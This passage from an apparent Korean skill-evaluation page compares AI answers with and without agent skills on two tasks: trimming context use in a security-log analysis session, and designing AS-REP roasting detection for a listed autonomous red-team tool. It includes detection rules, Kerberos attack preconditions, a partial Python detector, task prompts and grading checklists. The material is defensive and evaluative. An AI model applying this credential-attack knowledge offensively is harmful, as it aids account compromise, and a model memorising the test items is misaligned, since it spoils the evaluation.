uniq -c | sort -rn | head -20`, 상태코드 분포, `--summary/--top N/--json`. 스킬 적용: 같은 집계 명령, `head -n 2000 auth.log &gt; sample.log` 샘플 디버깅, 결과를 파일로 저장한 뒤 `grep -c`/`awk`로 재조회.</p></details></li><li><span>다음 세션으로 이어가기 위해 남길 것(결정·파일·검증 명령)을 구체적으로 적는다</span><span class='dot y'>✓</span><span class='dot n'>✕</span><span class='chg down'>놓침</span><details><summary>근거</summary><p>스킬 없이: &quot;work/NOTES.md에 공격 IP, 시간대, 임계값, 스크립트 현재 상태, 남은 작업&quot;을 기록하고, 새 세션은 &quot;NOTES.md와 요약 JSON만 읽고 시작&quot;하며, `work/run3.txt` 산출물과 diff 비교를 쓴다. 다만 인계용 검증 명령은 따로 없다. 스킬 적용 답은 `findings.md`에 IP, 임계값, 할 일만 적게 하고 스크립트 상태, 산출물 목록, 검증 명령이 없다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>통과 수가 같아 이 과제만으로는 효과를 말할 수 없음</div><div><b>출력 길이 (비용 참고)</b>3,399 → 2,544 토큰 (-25%)</div><div><b>한계</b>ctx-stats 는 실제 플러그인 통계를 보는 스킬인데 플러그인 없이 지시문만 넣어 실제 압축 효과는 재지 못함. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>컨텍스트 사용량을 숫자로 보여 주는 지시문이 있으면 긴 로그 분석 세션에서 무엇이 컨텍스트를 먹었는지 근거와 함께 파악하고 줄일 방법을 낼 수 있다.</span><b>과제</b><span>auth.log 3.2MB cat, nginx grep 800KB 3회, 스크립트 출력 120KB 5회가 쌓인 세션의 컨텍스트 현황을 점검하고 다음 세션 대책을 낸다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>원시 출력 총량을 숫자로 계산</li><li>가장 큰 소비 원인을 수치 근거로 지목</li><li>원시 출력 대신 요약·검색으로 대체하는 방법 제시</li><li>다음 세션에 남길 결정·파일·검증 명령 기재</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것, 같으면 차이 없음, 줄면 나빠진 것</span><b>측정 안 될 때</b><span>SKILL.md 가 통계 호출용이라 측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>보안 로그 분석 세션이 길어졌다. 지금까지 한 일: (1) auth.log 약 40,000줄을 cat 으로 읽음 (약 3.2MB), (2) nginx access.log 20,000줄을 grep 결과로 3번 출력함 (각 약 800KB), (3) 탐지 스크립트 detect_bruteforce.py 를 5번 수정·실행하며 매번 전체 stdout(약 120KB) 출력. 이 세션의 컨텍스트 사용 현황을 점검하고, 다음 세션에서도 끊기지 않게 하려면 무엇을 어떻게 바꿔야 하는지 구체적으로 제시하라. 실제 도구 출력이 없으면 위 수치로 계산해서 답하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>컨텍스트 사용 현황 (수치 기반 추정)</h1>
+<p>실제 토큰 카운터 출력은 없어서 말씀하신 바이트 수로 계산했습니다. 로그 텍스트는 IP, 타임스탬프, 숫자가 많아 토큰 효율이 낮으므로 3~4바이트/토큰으로 잡았습니다.</p>
+<table>
+<thead>
+<tr>
+<th>항목</th>
+<th>크기</th>
+<th>추정 토큰 (4B / 3B 기준)</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>auth.log 전체 <code>cat</code> (40,000줄)</td>
+<td>3.2MB</td>
+<td>약 80만 ~ 107만</td>
+</tr>
+<tr>
+<td>nginx grep 출력 3회 (3 × 800KB)</td>
+<td>2.4MB</td>
+<td>약 60만 ~ 80만</td>
+</tr>
+<tr>
+<td>detect_bruteforce.py 출력 5회 (5 × 120KB)</td>
+<td>0.6MB</td>
+<td>약 15만 ~ 20만</td>
+</tr>
+<tr>
+<td><strong>합계</strong></td>
+<td><strong>약 6.2MB</strong></td>
+<td><strong>약 155만 ~ 207만 토큰</strong></td>
+</tr>
+</tbody>
+</table>
+<ul>
+<li>200K 컨텍스트 창이라면 7~10배, 1M 창이라도 1.5~2배를 넘습니다.</li>
+<li>따라서 실제로는 하네스가 출력을 잘랐거나, 자동 요약(compaction)이 일어났거나, 앞부분이 이미 밀려났을 가능성이 큽니다. 이 세션의 초기 분석 내용은 신뢰하지 않는 편이 안전합니다.</li>
+<li>낭비 요인은 세 가지입니다.</li>
+<li>같은 nginx grep 결과를 3번 출력해 약 2/3가 순수 중복입니다.</li>
+<li>스크립트 출력 5회는 대부분 동일하고 변경분만 의미가 있습니다.</li>
+<li>auth.log 전체 출력은 사람이든 모델이든 읽을 수 없는 양이라 정보 가치가 거의 없습니다.</li>
+</ul>
+<h1>다음 세션을 위한 변경 사항</h1>
+<h2>1. 원칙: 로그는 컨텍스트에 넣지 않고 셸에서 집계한다</h2>
+<ul>
+<li>먼저 크기를 확인합니다: <code>wc -lc auth.log</code>, <code>ls -lh</code></li>
+<li><code>cat</code>은 쓰지 않습니다. 모든 명령 끝에 <code>| head -n 30</code>이나 <code>| head -c 4000</code>을 붙입니다.</li>
+<li>출력 상한은 기본 2KB(약 600토큰), 최대 10KB로 둡니다.</li>
+</ul>
+<h2>2. 집계 명령 예시 (auth.log)</h2>
+<pre><code class="language-bash"># 실패 로그인 상위 IP
+grep 'Failed password' auth.log \
+ | awk '{for(i=1;i&lt;=NF;i++) if($i==&quot;from&quot;) print $(i+1)}' \
+ | sort | uniq -c | sort -rn | head -20
+
+# 분 단위 시간대별 실패 건수 상위
+grep 'Failed password' auth.log | awk '{print $1,$2,substr($3,1,5)}' \
+ | sort | uniq -c | sort -rn | head -10
+
+# 대상 계정 분포
+grep 'Failed password' auth.log | grep -oP 'for (invalid user )?\K\S+' \
+ | sort | uniq -c | sort -rn | head -10
+</code></pre>
+<h2>3. nginx</h2>
+<pre><code class="language-bash">awk '{print $9}' access.log | sort | uniq -c | sort -rn      # 상태코드 분포
+awk '$9==401||$9==403{print $1}' access.log | sort | uniq -c | sort -rn | head -20
+grep -c 'POST /login' access.log                              # 건수만
+</code></pre>
+<p>같은 grep을 반복하지 말고, 한 번 걸러낸 결과를 파일로 저장해 재사용합니다.</p>
+<pre><code class="language-bash">mkdir -p work
+grep 'POST /login' access.log &gt; work/login.log
+wc -l work/login.log
+</code></pre>
+<h2>4. 스크립트 출력 규율 (detect_bruteforce.py)</h2>
+<ul>
+<li>스크립트에 <code>--summary</code>, <code>--top N</code>, <code>--json out.json</code> 옵션을 추가하고 기본 출력을 20줄 이내로 제한합니다.</li>
+<li>실행은 항상 파일로 리다이렉트하고 요약만 봅니다.
+  <code>bash
+  python detect_bruteforce.py &gt; work/run3.txt 2&gt;&amp;1; wc -l work/run3.txt; tail -n 20 work/run3.txt</code></li>
+<li>수정 후 재실행에서는 전체 출력 대신 변경분만 봅니다: <code>diff &lt;(head -50 work/run2.txt) &lt;(head -50 work/run3.txt)</code></li>
+<li>디버그 print는 <code>logging</code>(기본 WARNING)으로 바꾸고, 상세 로그는 파일로만 남깁니다.</li>
+</ul>
+<h2>5. 샘플링과 전처리</h2>
+<ul>
+<li>형식 확인은 <code>head -n 5</code>, <code>shuf -n 20</code>이면 충분합니다.</li>
+<li>의심 구간만 <code>sed -n '1200,1230p'</code>로 봅니다.</li>
+<li>관련 줄만 미리 추출해 작은 파일로 만들고(<code>grep sshd auth.log &gt; work/sshd.log</code>), 분석은 스크립트가 파일을 직접 읽어 수행하게 합니다.</li>
+</ul>
+<h2>6. 세션 운영</h2>
+<ul>
+<li>컨텍스트가 약 50% 찼을 때 <code>work/NOTES.md</code>에 다음을 기록합니다: 발견한 공격 IP, 시간대, 임계값, 스크립트 현재 상태, 남은 작업.</li>
+<li>새 세션은 NOTES.md와 요약 JSON만 읽고 시작합니다.</li>
+<li>이번 세션은 이미 한도를 넘은 것으로 보이므로 이어서 쓰지 말고 새 세션으로 넘어가는 것을 권장합니다.</li>
+</ul>
+<h1>개선 효과 추정</h1>
+<ul>
+<li>auth.log 집계 3종: 약 3KB</li>
+<li>nginx 집계 3종: 약 3KB</li>
+<li>스크립트 5회 요약 (각 약 2KB): 약 10KB</li>
+<li>합계는 약 16~20KB, 즉 약 5~6K 토큰입니다.</li>
+<li>기존 약 6.2MB 대비 <strong>약 99.7% 감소</strong>이며, 200K 창의 3% 안팎이라 같은 분석을 수십 배 반복해도 끊기지 않습니다.</li>
+</ul></div><div class='col'><h4>스킬 적용</h4><h2>컨텍스트 사용량 (입력 수치 기반 추정)</h2>
+<p>실제 도구 출력은 없어서 말씀하신 수치로 계산했습니다. <code>/ctx-stats</code>는 사용자가 직접 호출하는 스킬이라 제가 실행하지 않았습니다. 실측값이 필요하면 직접 실행해 주세요.</p>
+<table>
+<thead>
+<tr>
+<th>항목</th>
+<th>계산</th>
+<th>크기</th>
+<th>비중</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>auth.log <code>cat</code></td>
+<td>1회 × 3.2MB</td>
+<td>3,200KB</td>
+<td>51.6%</td>
+</tr>
+<tr>
+<td>nginx grep 출력</td>
+<td>3회 × 800KB</td>
+<td>2,400KB</td>
+<td>38.7%</td>
+</tr>
+<tr>
+<td>detect_bruteforce.py stdout</td>
+<td>5회 × 120KB</td>
+<td>600KB</td>
+<td>9.7%</td>
+</tr>
+<tr>
+<td><strong>합계</strong></td>
+<td></td>
+<td><strong>약 6.2MB</strong></td>
+<td>100%</td>
+</tr>
+</tbody>
+</table>
+<ul>
+<li>로그 텍스트는 대략 3~4바이트당 1토큰이라, 합계는 약 <strong>150만~200만 토큰</strong>입니다.</li>
+<li>이는 200K 컨텍스트의 약 8~10배입니다. 실제로는 출력이 잘리거나 자동 압축이 여러 번 일어났을 가능성이 큽니다. 그렇다면 초반에 읽은 내용은 이미 손실됐을 수 있습니다.</li>
+<li>가장 큰 낭비는 <code>cat auth.log</code>(단일 항목 최대)와 같은 grep 결과를 3번 반복 출력한 것입니다.</li>
+</ul>
+<h2>다음 세션에서 바꿀 것</h2>
+<p><strong>1. 원본 로그를 <code>cat</code>하지 않는다. 집계한 결과만 본다.</strong></p>
+<pre><code class="language-bash">wc -l auth.log
+grep &quot;Failed password&quot; auth.log \
+  | awk '{for(i=1;i&lt;=NF;i++) if($i==&quot;from&quot;) print $(i+1)}' \
+  | sort | uniq -c | sort -rn | head -20
+</code></pre>
+<p>nginx도 마찬가지로 상위 N개만 봅니다.</p>
+<pre><code class="language-bash">awk '{print $1}' access.log | sort | uniq -c | sort -rn | head -20
+awk '{print $9}' access.log | sort | uniq -c | sort -rn
+</code></pre>
+<p><strong>2. 같은 grep을 반복 출력하지 않고 파일로 저장한 뒤 필요한 부분만 본다.</strong></p>
+<pre><code class="language-bash">grep &quot;&lt;패턴&gt;&quot; access.log &gt; /tmp/hits.txt
+wc -l /tmp/hits.txt
+head -n 20 /tmp/hits.txt
+</code></pre>
+<p>이후 재조회는 <code>/tmp/hits.txt</code>에서 <code>grep -c</code>, <code>awk</code>, <code>head</code>로 합니다.</p>
+<p><strong>3. 스크립트 출력을 줄인다.</strong>
+- 실행은 <code>python detect_bruteforce.py &gt; out.txt 2&gt; err.txt; tail -n 20 out.txt</code>처럼 합니다.
+- 스크립트에 <code>--summary</code>와 <code>--top N</code> 옵션을 추가해 기본 출력을 요약(IP, 시도 횟수, 시간대)만 하게 합니다.
+- 상세 결과는 파일(CSV/JSON)로만 저장합니다.</p>
+<p><strong>4. 디버깅은 작은 샘플로 한다.</strong>
+- <code>head -n 2000 auth.log &gt; sample.log</code>로 수정·재실행을 반복하고, 확정된 뒤에만 전체 파일에 돌립니다.</p>
+<p><strong>5. 진행 상황을 파일에 기록한다.</strong>
+- <code>findings.md</code>에 확인된 공격 IP, 시간대, 임계값, 다음 할 일을 적어 둡니다. 세션이 끊겨도 이 파일만 읽으면 이어서 작업할 수 있습니다.</p>
+<h2>개선 효과 (예상)</h2>
+<ul>
+<li>auth 집계 약 5KB, nginx 집계 3회 × 약 3KB, 스크립트 요약 5회 × 약 2KB로 합계 약 <strong>24KB(약 7K 토큰)</strong>입니다.</li>
+<li>현재 6,200KB 대비 약 <strong>99.6% 감소</strong>이며, 200K 컨텍스트의 몇 %만 사용하게 됩니다.</li>
+</ul>
+<blockquote>
+<p>가장 큰 절감 항목은 auth.log 전체 <code>cat</code>(3.2MB)을 집계 명령 몇 줄로 대체하는 것입니다.</p>
+</blockquote></div></div></details><p class='src'><a href='https://github.com/mksglu/context-mode'>https://github.com/mksglu/context-mode</a></p></div></section><section class='detail' id='d2' role='dialog' aria-modal='true' aria-labelledby='h2'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>2위 · CLI · Python</div><h2 id='h2'>Decepticon<span class='own'>BitterSecurity</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>16.7k</b></span><span class='wk' title='이번 주 늘어난 스타'>+5.7k 이번 주</span></div></div><button class='pin' data-name='BitterSecurity/Decepticon' data-kw='[&quot;autonomous&quot;, &quot;decepticon&quot;, &quot;hacking&quot;, &quot;red&quot;, &quot;team&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>터미널 CLI 와 Docker Compose 스택으로 설치하는 자율 레드팀 에이전트다. 운영자가 승인한 대상과 RoE 를 받아 시작하며, 명령은 별도 네트워크의 Kali Linux 샌드박스 안에서 실행된다. Claude Code 와 Codex 용 운영자 가이드 스킬 설치도 지원한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>오픈소스 CLI 와 Docker Compose 스택 제공</li><li>Kali Linux 샌드박스와 관리 네트워크를 분리</li><li>모든 레드팀 작업은 운영자 승인 대상과 RoE 에서 시작</li><li>선택 기능인 Plan 모드가 계획 문서 7개를 만듦</li><li>pip install decepticon 으로 SDK 설치(neo4j 선택)</li><li>자체 웹 워크스페이스는 준비 중이며 현재 OSS 설치에는 포함되지 않음</li></ul><div class='apply' data-name='BitterSecurity/Decepticon'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig down'><b>-1</b><span>나빠짐</span></div><div class='hl'>체크 4/4 → 3/4 (통과 수 줄음), 출력 토큰 8,000 → 7,958</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:100%'></i></span><b>4/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:75%'></i></span><b>3/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>탐지에 쓸 구체적 Windows 이벤트 ID와 핵심 필드(사전 인증 유형, 결과 코드, 암호화 유형 등)를 명시한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;4768 … `PreAuthType`, `TicketEncryptionType`, `Status` … `PreAuthType == 0`&quot;, 4738·5136도 표로 제시. 스킬 적용: &quot;4768 … `PreAuthType`, `Status`, `TicketEncryptionType`, `IpAddress`&quot;, 4738·5136도 표로 제시.</p></details></li><li><span>공격의 전제조건(사전 인증 없음 설정 계정)을 탐지 조건과 연결해 설명한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;DONT_REQ_PREAUTH(UAC 0x400000)&quot; 설명 후 R4/R5로 플래그 설정 변경과 이후 4768을 상관. 스킬 적용: &quot;사전 조건인 플래그 설정은 4738 / 5136&quot;, R5에서 `NewUacValue &amp; 0x400000` 확인.</p></details></li><li><span>오탐 원인 2개 이상과 각각 줄이는 방법을 제시한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 레거시/Unix 클라이언트→계정 allowlist, 모의해킹→시간·출발지 예외, 다중 DC 중복→중복 제거. 스킬 적용: 레거시 서비스 계정→(계정, IP) allowlist, 스캐너→IP 제외, 0x6 오타→고유 계정 수 기준.</p></details></li><li><span>입력 JSON Lines 를 읽어 의심 이벤트를 걸러내는 동작 가능한 Python 핵심 코드가 있다</span><span class='dot y'>✓</span><span class='dot n'>✕</span><span class='chg down'>놓침</span><details><summary>근거</summary><p>스킬 없이: `load_events`가 JSONL을 한 줄씩 읽고 `norm_event`로 4768/4738/5136만 정규화하며 중복을 제거한다. `is_noauth_tgt`는 `preauth in (&quot;0&quot;,&quot;0x0&quot;)`로 완성돼 있다. 다만 `is_flag_enable`에서 잘린다. 스킬 적용: 정규화 헬퍼와 `Detector` 틀만 있고, 파일을 읽는 루프가 없으며 `on_4768`이 판정 전에 잘려 의심 이벤트를 거르는 코드가 없다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>통과 수가 줄어 이 과제에서는 개선 근거 없음</div><div><b>출력 길이 (비용 참고)</b>8,000 → 7,958 토큰 (-1%)</div><div><b>한계</b>스킬 넣은 쪽은 코드가 중간에 잘려 JSONL 로더가 없었음(길이 제한 영향 가능). 공격용 스킬이라 탐지 과제로만 시험. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>공격 기법 스킬의 절차·전제조건 지식이 있으면 블루팀이 AS-REP roasting 탐지 규칙을 이벤트 ID·조건·오탐까지 더 정확하게 쓴다.</span><b>과제</b><span>Windows 보안 이벤트 JSON Lines 에서 AS-REP roasting 을 탐지하는 Python 스크립트를 설계한다(탐지만).</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>이벤트 ID 와 핵심 필드 명시</li><li>공격 전제조건과 탐지 조건 연결</li><li>오탐 원인 2개 이상과 대응</li><li>JSONL 을 읽어 거르는 동작 가능한 코드</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>블루팀 입장에서 Windows 도메인 환경의 AS-REP roasting 공격을 탐지하는 Python 스크립트를 설계하라. 입력은 JSON Lines 로 내보낸 Windows 보안 이벤트 로그다. 어떤 이벤트 ID·필드·조건을 볼지, 오탐 원인과 줄이는 법, 탐지 임계값, 스크립트 뼈대(핵심 함수)를 제시하라. 공격 실행 방법이 아니라 탐지에만 집중하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>AS-REP Roasting 탐지 스크립트 설계 (블루팀)</h1>
+<h2>1. 탐지 원리</h2>
+<p><code>DONT_REQ_PREAUTH</code>(UAC <code>0x400000</code>) 속성이 켜진 계정은 Kerberos 사전 인증 없이 AS-REQ에 응답하고, 이때 KDC가 사용자 키로 암호화된 AS-REP를 돌려준다. 공격자는 이를 오프라인으로 크래킹한다. 따라서 도메인 컨트롤러(DC)에서 다음 세 가지를 본다.</p>
+<ol>
+<li>사전 인증 없는 TGT 발급 성공 (4768)</li>
+<li>한 출발지가 여러 계정을 훑는 패턴 (4768)</li>
+<li>계정에 해당 플래그가 설정되는 변경 (4738, 5136)</li>
+</ol>
+<h2>2. 사전 조건</h2>
+<ul>
+<li>모든 DC에서 <code>Audit Kerberos Authentication Service</code>의 성공/실패 감사를 켠다. 이 설정이 없으면 4768이 남지 않는다.</li>
+<li><code>Audit User Account Management</code>(4738)와 <code>Audit Directory Service Changes</code>(5136)를 켠다.</li>
+<li>모든 DC의 로그를 수집하고 중복을 제거한다.</li>
+<li>사전 인증 비활성 계정 목록을 AD에서 주기적으로 뽑아 allowlist 기준으로 쓴다.</li>
+<li>조회 필터: <code>userAccountControl:1.2.840.113556.1.4.803:=4194304</code></li>
+</ul>
+<h2>3. 이벤트·필드·조건</h2>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+<th>용도</th>
+<th>핵심 필드</th>
+<th>조건</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>4768</strong></td>
+<td>TGT 요청</td>
+<td><code>TargetUserName</code>, <code>TargetSid</code>, <code>IpAddress</code>, <code>PreAuthType</code>, <code>TicketEncryptionType</code>, <code>Status</code></td>
+<td><code>PreAuthType == 0</code> (핵심)</td>
+</tr>
+<tr>
+<td><strong>4738</strong></td>
+<td>계정 변경</td>
+<td><code>TargetUserName</code>, <code>SubjectUserName</code>, <code>UserAccountControl</code></td>
+<td>UAC 변경값에 <code>%%2096</code>("Don't Require Preauth" 활성화) 포함</td>
+</tr>
+<tr>
+<td><strong>5136</strong></td>
+<td>디렉터리 객체 변경</td>
+<td><code>ObjectDN</code>, <code>AttributeLDAPDisplayName</code>, <code>AttributeValue</code>, <code>OperationType</code>, <code>SubjectUserName</code></td>
+<td><code>userAccountControl</code> 값에 <code>0x400000</code> 비트가 켜지고 <code>OperationType</code>이 값 추가(<code>%%14674</code>)</td>
+</tr>
+</tbody>
+</table>
+<p>보조 필드는 다음과 같다.</p>
+<ul>
+<li><code>TicketEncryptionType</code>: <code>0x17</code>(RC4)이면 크래킹이 쉬워 심각도를 올린다. <code>0x12</code>(AES256)여도 탐지는 유지한다.</li>
+<li><code>Status</code>: <code>0x0</code>은 성공(실제 해시 유출 가능), <code>0x6</code>은 존재하지 않는 계정(사용자 열거 징후)이다.</li>
+<li><code>IpAddress</code>: <code>::ffff:</code> 접두어를 제거해 정규화한다.</li>
+</ul>
+<p><code>Status</code>가 <code>0x6</code>인 이벤트에서 <code>PreAuthType</code>이 어떻게 기록되는지는 환경과 OS 버전마다 다를 수 있다. 운영 로그로 먼저 확인하고 룰을 확정한다.</p>
+<h2>4. 룰과 임계값</h2>
+<table>
+<thead>
+<tr>
+<th>룰</th>
+<th>조건</th>
+<th>심각도</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>R1 단건</td>
+<td>4768, <code>PreAuthType=0</code>, <code>Status=0x0</code>, 컴퓨터 계정(<code>$</code>) 제외, allowlist 밖 계정</td>
+<td>High (RC4면 High, AES면 Medium)</td>
+</tr>
+<tr>
+<td>R1-b</td>
+<td>allowlist 계정이지만 출발지 IP가 허용 목록 밖</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>R2 스프레이</td>
+<td>동일 <code>IpAddress</code>가 5분 내 서로 다른 계정 ≥3개 (4768, <code>PreAuthType=0</code>)</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>R2 확대</td>
+<td>동일 조건에서 10분 내 ≥10개</td>
+<td>High</td>
+</tr>
+<tr>
+<td>R3 열거</td>
+<td>동일 IP가 10분 내 <code>Status=0x6</code> 서로 다른 계정 ≥10개</td>
+<td>Low~Medium (보조 신호)</td>
+</tr>
+<tr>
+<td>R4 설정 변경</td>
+<td>4738/5136에서 플래그 활성화</td>
+<td>High (변경자가 IT 관리 계정 목록 밖이면 Critical)</td>
+</tr>
+<tr>
+<td>R5 상관</td>
+<td>같은 계정에서 플래그 활성화 후 1시간 내 4768 <code>PreAuthType=0</code> 발생</td>
+<td>Critical (공격자가 플래그 설정, 로스팅, 원복하는 패턴)</td>
+</tr>
+</tbody>
+</table>
+<p>임계값은 시작값이다. 2~4주 관찰 후 환경의 기준선(baseline)에 맞춰 조정한다.</p>
+<h2>5. 오탐 원인과 감소 방법</h2>
+<table>
+<thead>
+<tr>
+<th>오탐 원인</th>
+<th>대응</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>레거시 앱, 비 Windows Kerberos 클라이언트(일부 Unix/Java/MIT 설정)가 의도적으로 플래그 사용</td>
+<td>AD 조회 결과로 계정 allowlist 생성, 정기 갱신</td>
+</tr>
+<tr>
+<td>위 계정이라도 정상 출발지는 고정적</td>
+<td><code>(계정, 출발지 IP)</code> 쌍으로 allowlist, 새 IP만 알림</td>
+</tr>
+<tr>
+<td>컴퓨터 계정, 특수 계정</td>
+<td><code>$</code> 종료 계정 제외, 필요 시 계정 유형 필터</td>
+</tr>
+<tr>
+<td>DC 자기 자신, 로컬호스트 IP(<code>::1</code>, <code>127.0.0.1</code>)</td>
+<td>정규화 후 제외</td>
+</tr>
+<tr>
+<td>승인된 모의해킹, 취약점 스캐너</td>
+<td>시간 창과 출발지를 함께 등록한 예외, 만료일 필수</td>
+</tr>
+<tr>
+<td>다중 DC 로그 중복</td>
+<td><code>(timestamp, user, ip, DC)</code> 기준 중복 제거</td>
+</tr>
+<tr>
+<td>로그 필드 포맷 차이</td>
+<td>정규화 계층에서 <code>PreAuthType</code>을 문자열/16진 모두 수용</td>
+</tr>
+</tbody>
+</table>
+<p>플래그가 설정된 계정 자체가 위험이므로, 탐지와 별개로 불필요한 계정은 플래그를 제거하고 해당 계정에는 길고 무작위인 비밀번호를 쓴다.</p>
+<h2>6. 스크립트 뼈대</h2>
+<p>```python</p>
+<h1>!/usr/bin/env python3</h1>
+<p>"""AS-REP roasting 탐지: Windows Security 이벤트(JSONL) 분석"""
+import json, sys, argparse
+from collections import defaultdict, deque
+from dataclasses import dataclass, field, asdict
+from datetime import datetime, timedelta</p>
+<p>UAC_DONT_REQ_PREAUTH = 0x400000
+RC4_TYPES = {"0x17", "0x18", "0x3", "0x1"}   # RC4/DES 계열</p>
+<p>CFG = {
+    "spray_window_min": 5, "spray_med": 3,
+    "spray_high_window_min": 10, "spray_high": 10,
+    "enum_window_min": 10, "enum_thresh": 10,
+    "correlate_window_min": 60,
+    "allow_accounts": set(),            # 정상적으로 플래그가 켜진 계정(소문자)
+    "allow_pairs": set(),               # {(계정, IP)}
+    "trusted_changers": set(),          # 속성 변경 권한이 있는 정상 관리 계정
+    "ignore_ips": {"::1", "127.0.0.1"},
+}</p>
+<p>@dataclass
+class Alert:
+    rule: str
+    severity: str
+    time: str
+    user: str = ""
+    src_ip: str = ""
+    detail: dict = field(default_factory=dict)</p>
+<h1>---------- 정규화 ----------</h1>
+<p>def _data(ev: dict) -&gt; dict:
+    """Winlogbeat / NXLog / 평면 구조 모두 수용"""
+    for path in (("winlog", "event_data"), ("EventData",)):
+        d = ev
+        for k in path:
+            d = d.get(k) if isinstance(d, dict) else None
+        if isinstance(d, dict):
+            return d
+    return ev</p>
+<p>def _eid(ev: dict):
+    v = ev.get("event_id") or ev.get("EventID") or (ev.get("winlog") or {}).get("event_id")
+    if isinstance(v, dict):
+        v = v.get("#text")
+    try:
+        return int(v)
+    except (TypeError, ValueError):
+        return None</p>
+<p>def _ts(ev: dict) -&gt; datetime:
+    raw = ev.get("@timestamp") or ev.get("TimeCreated") or ev.get("timestamp")
+    return datetime.fromisoformat(str(raw).replace("Z", "+00:00"))</p>
+<p>def norm_ip(ip: str) -&gt; str:
+    ip = (ip or "").strip()
+    return ip[7:] if ip.lower().startswith("::ffff:") else ip</p>
+<p>def norm_event(ev: dict):
+    eid = _eid(ev)
+    if eid not in (4768, 4738, 5136):
+        return None
+    d = _data(ev)
+    return {
+        "id": eid, "ts": _ts(ev), "dc": ev.get("computer_name") or ev.get("Computer", ""),
+        "user": str(d.get("TargetUserName", "")).lower(),
+        "ip": norm_ip(d.get("IpAddress", "")),
+        "preauth": str(d.get("PreAuthType", "")).strip(),
+        "enc": str(d.get("TicketEncryptionType", "")).lower(),
+        "status": str(d.get("Status", "")).lower(),
+        "uac": str(d.get("UserAccountControl", "")),
+        "subject": str(d.get("SubjectUserName", "")).lower(),
+        "attr": d.get("AttributeLDAPDisplayName", ""),
+        "attr_val": str(d.get("AttributeValue", "")),
+        "op": str(d.get("OperationType", "")),
+        "object_dn": d.get("ObjectDN", ""),
+    }</p>
+<p>def load_events(path):
+    seen = set()
+    with open(path, encoding="utf-8") as f:
+        for line in f:
+            try:
+                e = norm_event(json.loads(line))
+            except (json.JSONDecodeError, ValueError):
+                continue
+            if not e:
+                continue
+            key = (e["id"], e["ts"].isoformat(), e["user"], e["ip"], e["dc"])
+            if key in seen:           # 다중 DC/중복 수집 제거
+                continue
+            seen.add(key)
+            yield e</p>
+<h1>---------- 판별 헬퍼 ----------</h1>
+<p>def is_noauth_tgt(e) -&gt; bool:
+    return e["id"] == 4768 and e["preauth"] in ("0", "0x0")</p>
+<p>def is_flag_enable(e) -&gt; bool:
+    if e["id"] == 4738:
+        return "%%2096" in e["uac"]
+    if e["id"] == 5136 and e["attr"].lower() == "useraccountcontrol":
+        try:
+            return bool(int(e["attr_val"]) &amp; UAC_DONT_REQ_PREAUTH) and e["op"] == "%%14674"
+        except ValueError:
+            return False
+    return False</p>
+<p>def user_from_dn(dn: str) -&gt; str:      # 5136은 ObjectDN에서 CN 추출
+    return dn.split(",")[0].replace("CN=", "").lower() if dn else ""</p>
+<h1>---------- 룰 ----------</h1>
+<p>def rule_single(e):
+    """R1/R1-b: 사전 인증 없는 TGT 성공 발급"""
+    if not is_noauth_tgt(e) or e["status"] != "0x0":
+        return None
+    if e["user"].endswith("$") or e["ip"] in CFG["ignore_ips"]:
+        return None
+    in_allow = e["user"] in CFG["allow_accounts"]
+    if in_allow and (e["user"], e["ip"]) in CFG["allow_pairs"]:
+        return None
+    if in_allow:
+        sev, rule = "Medium", "R1b-ALLOWED_ACCOUNT_NEW_SOURCE"
+    else:
+        sev, rule = ("High" if e["enc"] in RC4_TYPES else "Medium"), "R1-NOPREAUTH_TGT"
